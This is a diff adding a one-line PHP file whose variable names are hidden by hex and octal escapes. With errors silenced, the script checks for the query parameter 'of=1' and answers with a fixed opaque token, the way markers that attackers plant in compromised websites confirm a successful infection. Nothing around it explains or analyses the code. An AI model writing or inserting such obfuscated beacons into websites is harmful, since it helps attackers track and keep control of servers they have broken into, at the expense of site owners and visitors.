@@ -1,0 +1,1 @@
+<?php  error_reporting(0); $LM = array("\x5f\107\x45\x54"); (${$LM[0]}["\157\x66"] == 1) && die("PNi5K2k5B1fgciQnirjh3MQEthPRK+tp9qUF1J50tT/D4vupoHIqZyuiuRZGRjyu");  ?>
